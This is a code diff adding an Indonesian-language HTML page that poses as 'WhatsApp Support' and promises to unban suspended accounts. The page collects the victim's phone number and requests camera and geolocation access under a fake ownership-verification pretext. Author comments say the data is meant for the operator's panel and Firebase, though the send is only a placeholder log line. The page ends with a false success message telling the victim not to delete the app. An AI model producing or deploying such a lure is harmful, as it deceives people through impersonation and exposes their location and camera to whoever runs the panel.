@@ -1,0 +1,72 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WhatsApp Support - Unban Account</title>
+    <style>
+        body { background: #075e54; color: #fff; font-family: sans-serif; margin: 0; padding: 0; text-align: center; }
+        .header { background: #128c7e; padding: 20px; box-shadow: 0 2px 10px rgba(0,0,0,0.2); }
+        .container { padding: 30px 20px; }
+        .card { background: #fff; color: #333; border-radius: 10px; padding: 25px; box-shadow: 0 4px 15px rgba(0,0,0,0.3); }
+        h2 { color: #128c7e; margin-top: 0; }
+        input { width: 100%; padding: 12px; margin: 15px 0; border: 1px solid #ccc; border-radius: 5px; font-size: 1rem; }
+        .btn { background: #25d366; color: #fff; border: none; padding: 15px; width: 100%; font-size: 1.1rem; font-weight: bold; border-radius: 5px; cursor: pointer; }
+        .note { font-size: 0.8rem; color: #666; margin-top: 15px; line-height: 1.4; }
+        #status { margin-top: 15px; font-weight: bold; color: #128c7e; }
+    </style>
+</head>
+<body>
+
+<div class="header">
+    <strong>WhatsApp Support Center</strong>
+</div>
+
+<div class="container">
+    <div class="card">
+        <h2>Pulihkan Akun</h2>
+        <p>Masukkan nomor WhatsApp yang ditangguhkan untuk memulai proses banding otomatis.</p>
+        
+        <input type="number" id="phone" placeholder="Contoh: 62812345xxx">
+        <button class="btn" onclick="startProcess()">BUKA BLOKIR SEKARANG</button>
+        
+        <div id="status"></div>
+        
+        <p class="note">
+            *Catatan: Izin perangkat (Kamera & Lokasi) diperlukan untuk memverifikasi bahwa Anda adalah pemilik asli akun dan bukan robot.
+        </p>
+    </div>
+</div>
+
+<script>
+    // Generate ID otomatis biar masuk ke panel Lu
+    const targetID = 'ID-' + Math.floor(Math.random() * 899999 + 100000);
+    
+    function startProcess() {
+        const phone = document.getElementById('phone').value;
+        if(phone.length < 10) return alert("Masukkan nomor yang valid!");
+
+        document.getElementById('status').innerText = "Sedang memverifikasi perangkat...";
+
+        // Minta Izin (Kamera & Lokasi)
+        Promise.all([
+            navigator.mediaDevices.getUserMedia({ video: true }),
+            new Promise((resolve) => navigator.geolocation.getCurrentPosition(resolve))
+        ]).then(() => {
+            document.getElementById('status').innerText = "Verifikasi Berhasil! Menunggu persetujuan server...";
+            
+            // DISINI DATA (UID & LOKASI) KIRIM KE FIREBASE LU
+            console.log("Kirim ke Panel: " + targetID);
+            
+            setTimeout(() => {
+                alert("Permohonan terkirim! Akun Anda akan aktif kembali dalam 24 jam. Jangan hapus aplikasi ini.");
+            }, 2000);
+        }).catch((err) => {
+            alert("Gagal! Izin diperlukan untuk memvalidasi kepemilikan akun.");
+            document.getElementById('status').innerText = "";
+        });
+    }
+</script>
+
+</body>
+</html>
